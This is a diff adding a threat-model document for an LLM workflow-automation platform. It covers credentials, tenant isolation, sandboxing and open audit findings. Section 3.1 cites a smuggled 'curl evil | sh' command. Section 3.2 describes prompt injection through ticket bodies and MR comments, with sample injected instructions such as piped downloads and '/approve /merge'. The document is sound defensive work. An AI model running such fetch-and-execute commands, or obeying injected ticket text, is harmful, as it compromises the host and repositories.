@@ -1,0 +1,358 @@
+# d3bs threat model
+
+Written from the 2026-09-02 review's attacker set, verified against the
+code as it stands after Phase 0 (`git log`, current `main`: `429e7b9`
+"chore: tick Phase 0 of the 2026-09-02 review"). Where a finding from
+that review is already closed, this document says so and cites the test
+that proves it; where it is still open, it says that too, with the plan
+phase that closes it. This is a living document — when a cited
+mechanism or test changes, update the citation in the same PR.
+
+Referenced throughout: `tasks/review-2026-09-02.md` (the source audit,
+finding IDs like C1/H5/M16), `ARCHITECTURE.md` §7 (the security
+invariants this document expands on) and §5 of the review (the phased
+remediation plan).
+
+---
+
+## 1. Assets
+
+| Asset | Where it lives | Why it matters |
+|---|---|---|
+| **Tenant/provider credentials** (GitLab/GitHub/Jira PATs) | OS keyring (web mode, `core/credentials.py`); Fernet-encrypted per-tenant rows (hosted, `hosted/secrets.py`) | Repo write access, ticket read/write, MR merge rights under the bot's identity |
+| **LLM API keys** (tenant BYO + `D3BS_PLATFORM_LLM_*`, plus `D3BS_MASTER_KEY` that encrypts everything else) | Env (web); Fernet-encrypted (hosted, keyed by the master key) | Spend, potential prompt/output exfiltration to a third party if leaked; the master key is the skeleton key for every tenant credential |
+| **The workflow document** (YAML graph: nodes, agent instructions, action args, edge conditions) | Store `workflows` table / builtin YAML | It IS the automation — a malicious or careless author can wire an agent's tool whitelist, a webhook trigger's target host, or an action's raw args |
+| **Run state** (run rows, `doc_json` snapshot, execution outputs, journal) | Store (SQLite/Postgres), SSE stream, `GET /api/runs/{id}` | May carry resolved secrets today (H5, open — see §3.3) or scrubbed-but-imperfect tool output (M8, partially open) |
+| **The host / worker process** | The machine running `d3bs web`, `d3bs serve`+`d3bs worker`, or a self-hosted CI runner | Runs the sandbox orchestration, holds the Docker socket, is where an escaped or unsandboxed command actually executes |
+| **The developer's laptop (web mode)** | Wherever `d3bs web` runs | Single-user bearer token lives in a browser and on disk (`~/.local/state/d3bs/web_token`, mode `0600`); an operator who opts a workflow into `D3BS_SANDBOX_NETWORK=bridge` exposes the sandbox to the host's LAN |
+
+---
+
+## 2. Trust boundaries per delivery mode
+
+```mermaid
+flowchart TB
+    subgraph CLIWeb["CLI / d3bs web — single user, SQLite"]
+        Dev["Developer"] -- "bearer token (0600)" --> WebProc["d3bs web<br/>API+engine+scheduler"]
+        WebProc --> SQLite[("SQLite")]
+        WebProc -- "resolves at bind time" --> Keyring[("OS keyring<br/>PAT, LLM key")]
+        WebProc -- "spawns, --rm" --> SandboxCLI["Docker sandbox<br/>network=none default"]
+    end
+
+    subgraph Hosted["d3bs serve + N workers — multi-tenant, Postgres"]
+        Provider["GitHub/GitLab/Jira"] -- "signed, tenant-token routed" --> APIpod["serve API pod<br/>(never executes)"]
+        APIpod <-- "Postgres only" --> PG[("Postgres<br/>tenant-scoped rows")]
+        Worker["worker<br/>(never serves HTTP)"] <-- "Postgres only" --> PG
+        Worker -- "resolves, audited" --> Fernet[("Fernet-encrypted<br/>per-tenant creds")]
+        Worker -- "spawns, --rm" --> SandboxHosted["Docker sandbox<br/>shared socket per host"]
+    end
+
+    subgraph Export["Export pack — foreign harness, no d3bs backend"]
+        Harness["Claude Code / Codex /<br/>Gemini CLI (untrusted)"] -- "MCP tool calls only" --> Sidecar["d3bs-runtime sidecar<br/>pinned workspace, 9 tools"]
+        Sidecar -- "git / provider calls" --> UserEnv[("User's own env<br/>PAT, keys")]
+    end
+```
+
+**CLI / `d3bs web` (single-user, SQLite).** One operator trusts their
+own workflows and their own machine. The boundary that matters is
+*inside* the process: the LLM-controlled sandbox vs. the host running
+`d3bs web`. There is no cross-tenant boundary — the single bearer token
+is an authentication formality, not an authorization boundary (`api/auth.py`
+`WEB_PRINCIPAL` is a single constant identity).
+
+**Hosted `d3bs serve` + `d3bs worker` (multi-tenant, Postgres).** Two
+boundaries stack: tenant-vs-tenant (every store read/write scoped by
+`tenant_id`, credentials Fernet-encrypted per tenant, webhook ingress
+per-tenant-token) and workload-vs-control-plane (API pods never execute
+workflow code; workers never serve HTTP; they share only Postgres —
+`ARCHITECTURE.md` §10). Within a worker host, tenants currently share
+one Docker socket and one `d3bs worker` process (H14's residual —
+process-level, not task-per-run, isolation; see §3.6 and
+`docs/sandbox-decision.md`).
+
+**Export pack in a foreign harness.** No d3bs backend is involved at
+all. The user's own AI harness (Claude Code, Codex, Gemini CLI, any
+MCP client) is *fully untrusted* from d3bs's perspective — it is not
+"our" sandbox, it has no permission model d3bs controls. The one
+trusted, deterministic component is the `d3bs-runtime` sidecar, which
+performs git/provider side effects so the harness's model never needs
+raw credentials in its context. The sidecar's own workspace pinning and
+curated-tool allowlist (closing C1 — see §3.1) is therefore the entire
+security boundary for this mode; there is no sandbox, no tenant
+isolation, and no network policy d3bs enforces — the user's own
+environment is the trust boundary.
+
+---
+
+## 3. Attacker set
+
+### 3.1 (a) Malicious workflow author on a shared tenant
+
+**Entry points**: action `with:` args, agent tool whitelists and
+`hooks:`, edge conditions, webhook `trigger.map`, the raw YAML a tenant
+PUTs to `/api/workflows/{name}`.
+
+**Enforced today**:
+- Curated action arg models, not free-form dicts. The old `run_action`
+  escape hatch (the whole registry with raw args — the C1 exploit path)
+  is **removed**; `runtime/server.py` exposes exactly 9 named-parameter
+  MCP tools (`server.py:266-385` —
+  `tests/unit/test_runtime_server.py::test_run_action_is_not_a_callable_tool`).
+  `git.commit_all`'s `run_id` is engine-assigned, regex-validated, and
+  `shlex.quote`d (`core/workflow/builtin_actions.py:135-167`).
+- Host-match guards on every provider call (`gitlab.py:_check_host()`)
+  refuse to send the tenant PAT to a host that doesn't match the
+  configured repo (closes H1) — `tests/unit/test_round3_high.py::test_h2_push_branch_rejects_foreign_host`.
+- Branch refspec validation (closes H3) —
+  `test_round3_high.py::test_h2_push_branch_rejects_bad_branch`.
+- `.git/` denied by both guard-hook implementations
+  (`core/hooks.py:guard_file_tools_to_workspace`,
+  `core/drivers/native_tools.py`) — an agent can't rewrite `.git/config`
+  to redirect the push URL — `tests/unit/test_hooks.py::test_guard_denies_git_internals*`.
+- Self-loop edges and unbounded cycle-cap persistence closed (M17/M10)
+  — `tests/unit/test_workflow_engine.py`.
+
+**Explicitly out of scope today** (all Phase 1, PR 1.5, not owned by
+this PR):
+- The condition/template language is full Jinja `SandboxedEnvironment`
+  (mutable — `$trigger.update(...)` mutates run context; `'a'*10**10`
+  can block the event loop) — M1.
+- Schema numeric knobs (`max_duration`, `retry.max`, `backoff_seconds`,
+  `timeout_seconds`) are unbounded — M2.
+- `run_tests`'s prefix-allowlist-then-`sh -c` still permits
+  `pytest -q; curl evil | sh` — M9.
+- `mr_id`/`head_sha` interpolate into provider URL paths with only
+  light validation (M4) — partially mitigated by the host-match guards
+  above, not yet regex+quoted everywhere.
+
+**Residual risk / plan**: the condition-language freeze is a Phase 3
+decision (review §2 item 10 — CEL vs. restricted AST); until then M1's
+mutability and unbounded-compute exposure is real for any tenant that
+can author a workflow.
+
+### 3.2 (b) Prompt-injected LLM (tool arguments and prose)
+
+**Entry points**: ticket body, MR/PR review comments, CI payload JSON,
+webhook fields reachable via `$trigger.*`, RAG snippets from
+`context.search` — all of these can end up as text an agent reads and
+may act on.
+
+**Enforced today**:
+- The recorder-tool doctrine: every side effect that leaves the process
+  is deterministic Python acting on Pydantic-validated recorder output,
+  never a raw LLM tool call (`ARCHITECTURE.md` §7 invariant 1).
+- SDK driver tool restriction is now real, not advisory (closes C2):
+  `disallowed_tools = SDK_BUILTIN_TOOLS - whitelist`, a `can_use_tool`
+  deny-by-default callback, structural guard hooks
+  (`route_bash_to_sandbox`, `guard_file_tools_to_workspace`,
+  `scrub_secrets`) injected **unconditionally** whenever Bash/file tools
+  are whitelisted (not opt-in via the agent's own `hooks:` YAML), and a
+  hard refusal to start any run whitelisting a sandbox-required tool
+  with `sandbox is None` (`core/stage_runner.py:274-401`) —
+  `tests/unit/test_stage_runner.py::test_disallowed_tools_is_builtins_minus_whitelist`
+  and three sibling tests in the same file.
+- Tool output is scrubbed via the SDK's `updatedToolOutput`/
+  `updatedMCPToolOutput` reconstruction, not `block` (which would just
+  hide the failure) — `core/handler_registry.py:85-151`.
+
+**Explicitly out of scope today**: **the system prompt boundary itself
+is unfixed (H6, open, Phase 1 PR 1.3, not owned by this PR)**. The
+system prompt is the rendered agent template; the user turn is the
+literal string `"Begin."` (`core/stage_runner.py:396,421`, confirmed
+unchanged on this branch). Ticket bodies, MR comments, CI JSON, and RAG
+snippets are spliced into the system prompt **unlabelled** — no
+`<untrusted source=...>` fence separates developer intent from
+attacker-controlled text; `prompts/comment_handler.md` still says "the
+reviewer is right by default." No project-membership gate on
+comment-driven edits, no outbound sanitizer yet either.
+
+**Residual risk / plan**: until PR 1.3 lands, a ticket body or MR
+comment that reads like an instruction ("run `curl ... | sh`",
+"\n/approve\n/merge") is indistinguishable, at the prompt level, from
+the developer's own words. The tool-restriction layer above is the
+only thing standing between that text and a host-capable action — it
+holds, but it's defense in depth for a boundary that should also exist
+one layer up, at the prompt itself.
+
+### 3.3 (c) Attacker controlling a webhook payload / ticket / MR comment / repo contents
+
+**Entry points**: `POST /webhooks/{provider}/{tenant_token}`, ticket
+fields fetched by `jira.fetch_ticket`, MR/PR comment bodies, files in a
+cloned repo an agent reads.
+
+**Enforced today**:
+- Webhook ingress is fail-secure and constant-shape: an unknown or
+  suspended tenant's token 404s identically to a bad one
+  (`api/webhooks_tenant.py:83-84`); a tenant with no stored provider
+  secret 401s **before any HMAC is computed** (line 91-94); signature
+  verification runs before JSON parsing (line 96-98) —
+  `tests/unit/test_serve_security_matrix.py::test_webhook_bad_token_404`
+  and two sibling tests, plus `tests/unit/test_webhooks_tenant.py`.
+- Hosted webhook delivery is now exactly-once at the run level, not the
+  queue-claim level (closes C3): the run row is created directly
+  `parked, wake_at=now()` and the queue event acked with the run id
+  recorded **before** the run is driven (`hosted/dispatch.py`); a
+  redelivery carrying a `run_id` adopts the existing run instead of
+  duplicating —
+  `tests/integration/test_dispatch_pg.py::test_redelivery_with_run_id_adopts_without_duplicating`.
+  The claim predicate now also respects `attempts < max_attempts` with a
+  dead-letter sweep (closes M14, `hosted/queue.py:59-61,116-131`).
+
+**Explicitly out of scope today**:
+- SSRF from tenant-supplied base URLs (H4): the API pod POSTs to
+  `{base_url}/chat/completions`/`/embeddings` for the builder and
+  context store with no scheme/DNS/private-range validation at write
+  time (`api/connectors.py:305-312`), and up to 300 bytes of an upstream
+  error body round-trips to the client. **Phase 1 (PR 1.2)**, not owned
+  by this PR, still open.
+- Webhook body-size limits and audit-before-verify ordering (M7) — an
+  unbounded `request.body()` read; the legacy path still audits before
+  verifying. **Phase 1 (PR 1.6)**.
+- `context.add` lets model output persist as RAG documents with no
+  provenance — a cross-run injection vector (L9). No fix scheduled yet.
+
+**Residual risk / plan**: the webhook *ingress* boundary (this PR's own
+test coverage) is solid; what an attacker can make a *trusted* webhook
+payload cause once inside a workflow (SSRF via a connector base URL,
+unbounded body reads) is Phase 1 work in flight on parallel branches,
+not yet merged.
+
+### 3.4 (d) Network attacker on the LAN (web mode)
+
+**Entry points**: the sandbox container's network, when a workflow opts
+into `D3BS_SANDBOX_NETWORK=bridge` (`ARCHITECTURE.md` §7 invariant 6);
+the `d3bs web` bearer token if the developer's machine or browser is
+compromised.
+
+**Enforced today**:
+- Sandbox network default is `none`, not `bridge` (closes H14's
+  documentation gap — `core/sandbox/docker.py:230`) —
+  `tests/unit/test_sandbox_docker.py::test_default_network_flag_is_none`.
+- `--cap-drop ALL` unconditional, `noexec,nosuid` tmpfs for `/tmp`,
+  bounded (1 MiB/stream) exec output, `timeout -s KILL` per command with
+  a host-side backstop that force-kills a hung container's process group
+  — `core/sandbox/docker.py`,
+  `tests/unit/test_sandbox_docker.py::test_cap_drop_all_always_present`
+  and siblings.
+- The web bearer token is generated with `secrets.token_urlsafe(32)`,
+  written mode `0600`, compared with `hmac.compare_digest`
+  (`api/auth.py:47-57,103`).
+
+**Explicitly out of scope today**: read-only rootfs and running as the
+host uid/gid are opt-in, not default (`D3BS_SANDBOX_READONLY_ROOTFS`,
+`D3BS_SANDBOX_RUN_AS_HOST_USER`) — many images `pip install`/`npm
+install` at runtime and would break under either, so this is a
+documented trade-off, not a gap. The web bearer token still has no
+rotation command and is echoed once at generation.
+
+**Residual risk / plan**: low — this is the smallest attacker set d3bs
+reasons about (a trusted single operator's own LAN). No plan-phase work
+is scheduled specifically for it beyond the sandbox posture already
+closed in Phase 0.
+
+### 3.5 (e) Another tenant (hosted)
+
+**Entry points**: any authenticated API call as tenant B against a
+resource tenant A owns; the shared worker host's Docker socket and
+`run_root`/`cache_root` directories; the principal cache.
+
+**Enforced today**:
+- Every route resolves its store via `store_for(request)` →
+  `base_store.scoped(principal.tenant_id)` — one seam, reused across
+  every router, never reimplemented (`api/runs.py:24-35`). `get_run`
+  filters by `tenant_id` at the SQL layer when scoped
+  (`hosted/store.py:228-240`).
+  `tests/unit/test_serve_security_matrix.py::test_cross_tenant_404`
+  parametrizes this over every id-scoped resource (runs, executions,
+  channels, resume, events, workflows, layout, agents, context) by
+  enumerating `app.routes` at test time, plus isolation checks for
+  connectors/billing/usage (no id-scoped 404 path, only a "sees only
+  its own" contract); `tests/integration/test_api_serve_pg.py::test_cross_tenant_isolation`
+  covers the same contract against real Postgres.
+- API keys are hashed, revocation and tenant suspension both fail
+  closed (`hosted/tenants.py:128-147`) —
+  `tests/unit/test_serve_security_matrix.py::test_revoked_key_401`.
+- Credentials are Fernet-encrypted with every resolve audited
+  (`hosted/secrets.py`).
+
+**Explicitly out of scope / partial**:
+- **M16, still true today**: roughly 18 run-keyed `PostgresWorkflowStore`
+  methods (`set_run_status`, `park_run`, `list_executions`, `frontier`,
+  `channels`, `journal_*`, …) do not themselves filter by `tenant_id` —
+  they trust the caller to have already resolved the row through a
+  tenant-scoped read. Every current handler does exactly that
+  (`_get_run_or_404` before any mutation), and run ids are `uuid4` (no
+  enumerable id space to probe), so there is **no reachable IDOR today**
+  — but it is one forgotten `_get_run_or_404` away from a full one. The
+  fix (a tenant predicate on every method, or Postgres RLS) is review
+  item §2.14, not scheduled to a specific Phase 1/2 PR yet.
+- The principal cache (`api/auth.py`, `_CACHE_TTL_SECONDS = 30.0`) is
+  keyed by the plaintext bearer token with no active invalidation on
+  revoke — a revoked key is honored for up to 30s after revocation
+  (L6). This is documented, intentional eventual consistency, not a
+  bug; `tests/unit/test_serve_security_matrix.py::test_principal_cache_window_then_denied`
+  asserts exactly this contract (a stale hit survives within the
+  window; the next verification after it expires is denied).
+- Hosted sandbox isolation is process-level (shared Docker socket per
+  worker host), not per-run task isolation — see §3.6.
+
+**Residual risk / plan**: the M16 gap is real but currently
+unreachable; closing it structurally (rather than relying on every
+future handler remembering to pre-check) is worth doing before hosted
+takes on more than "private beta, trusted tenants" (review §3, Phase 3
+decision 1).
+
+### 3.6 (f) A compromised dependency
+
+**Entry points**: the Python dependency closure (`pyproject.toml`), the
+Next.js frontend's npm closure (`d3bs-web`), the sandbox base image
+(`Dockerfile.sandbox`), GitHub Actions steps.
+
+**Enforced today**: `security.yml` runs `pip-audit`/`gitleaks`/`trivy`
+weekly; the sandbox posture (§3.4) limits the blast radius of a
+compromised package *running inside a workflow's sandbox* even if it
+can't limit one running in the `d3bs serve`/`worker` process itself.
+
+**Explicitly out of scope today** (H13, M18–M20, all still open on this
+branch — none were in Phase 0's scope):
+- No lockfile (`uv.lock`); `security.yml` audits a narrower dependency
+  closure (`[dev]`) than what actually ships (`[dev,claude,postgres]`).
+- The sandbox base image floats (`debian:bookworm-slim`, unpinned tool
+  versions); Dependabot alerts are disabled on both repos; no branch
+  protection exists (private free-plan GitHub — M18).
+- No SBOM, no release-time `pip-audit` on the built wheel, no
+  provenance attestation.
+
+**Residual risk / plan**: this is the least-covered attacker in the
+current codebase — none of it shipped in Phase 0, and Phase 1 doesn't
+target it either. It's Phase 4 ("Operational fundamentals") in the
+review's plan: `uv.lock` + `uv sync --frozen`, digest-pinned sandbox
+base, SHA-pinned Actions, a real release workflow. Until then, treat
+`main` as running on a floating, unaudited-at-the-full-closure
+dependency tree.
+
+---
+
+## 4. Documented invariants (ARCHITECTURE.md §7)
+
+| # | Invariant | Enforcement mechanism | Test | Status |
+|---|---|---|---|---|
+| 1 | LLM decides, orchestrator acts | Recorder-tool doctrine (`core/toolcore.py`); SDK driver `disallowed_tools`/`can_use_tool`/unconditional guard hooks (`core/stage_runner.py`) | `tests/unit/test_stage_runner.py` | **Full** |
+| 2 | Secrets never reach the model | `core/secret_scrubber.py`; `PostToolUse` `updatedToolOutput`/`updatedMCPToolOutput` reconstruction (`core/handler_registry.py`); `.git/` deny (`core/hooks.py`, `core/drivers/native_tools.py`) | `tests/unit/test_round3_high.py`, `tests/unit/test_hooks.py`, `tests/unit/test_security_hardening.py` | **Partial** — the known-literal list isn't yet the complete process-credential inventory (M8); serve mode's read-path redactor is explicitly pattern-only by design today (`api/app.py:195-199`: "per-tenant known-literal scrubbing happens where events originate"). Phase 1 (PR 1.4). |
+| 3 | Prompt templates are not an exfiltration channel | Intended: `${VAR}`/`${secret:KEY}` resolved for action args only, never agent prompts | none yet | **Open (violated today)** — H5: substitution is textual over the whole YAML before parse, including agent `inputs:`, so a secret can become a Jinja parameter in a system prompt. Also snapshotted in plaintext in `doc_json` and returned by `GET /api/runs/{id}` unredacted. Phase 1 (PR 1.1). |
+| 4 | Tenant isolation (hosted) | Hashed API keys + fail-closed verification (`hosted/tenants.py`); Fernet-encrypted credentials + audit (`hosted/secrets.py`); `scoped(tenant_id)` store views (`hosted/store.py`); fail-secure webhook ingress (`api/webhooks_tenant.py`) | `tests/unit/test_serve_security_matrix.py`, `tests/integration/test_tenancy_pg.py`, `tests/integration/test_api_serve_pg.py` | **Partial** — M16: several run-keyed store methods don't filter by tenant directly; unreachable today only because every handler pre-checks ownership and ids are `uuid4`. |
+| 5 | Managed inference cannot mix with tenant keys | `tenant_runtime.py:resolve_tenant_config` (explicit BYO-vs-managed boolean, audited); `hosted/billing.py` admission control | `tests/integration/test_billing_pg.py`, `tests/unit/test_serve_security_matrix.py` (`test_trigger_402_when_managed_quota_exhausted`, `test_builder_402_when_managed_quota_exhausted`) | **Partial** — trigger and builder both admission-check; `POST /runs/{id}/resume` does not yet (PR 1.7; `tests/unit/test_serve_security_matrix.py::test_resume_402_when_managed_quota_exhausted` is `xfail(strict=True)` on this branch for exactly this reason). |
+| 6 | Sandboxed repo work | `core/sandbox/docker.py`: `network_mode=none` default, `--cap-drop ALL`, `noexec,nosuid` tmpfs, bounded exec output, timeout-kill, orphan GC | `tests/unit/test_sandbox_docker.py`, `tests/unit/test_security_hardening.py` | **Full** for what's implemented — still process-level isolation (shared Docker socket per worker host in hosted mode), not per-run task isolation. Task-per-run (Fargate) is a named, undecided-to-build Phase 5 item (`docs/sandbox-decision.md`). |
+
+---
+
+## 5. What this document is not
+
+It is not a penetration-test report, and it does not claim any of the
+"enforced today" mechanisms are bug-free — only that they exist, are
+tested, and address the specific finding cited. It does not cover the
+`d3bs-web` frontend's own threat surface (H12 — bearer token in
+`localStorage`, CSP) beyond noting it as out of scope for this repo;
+see `lzinik/d3bs-web` for that. Method notes and limits mirror the
+source review's §4: reading code and running local, side-effect-free
+checks — no external services, no red-team exercise.
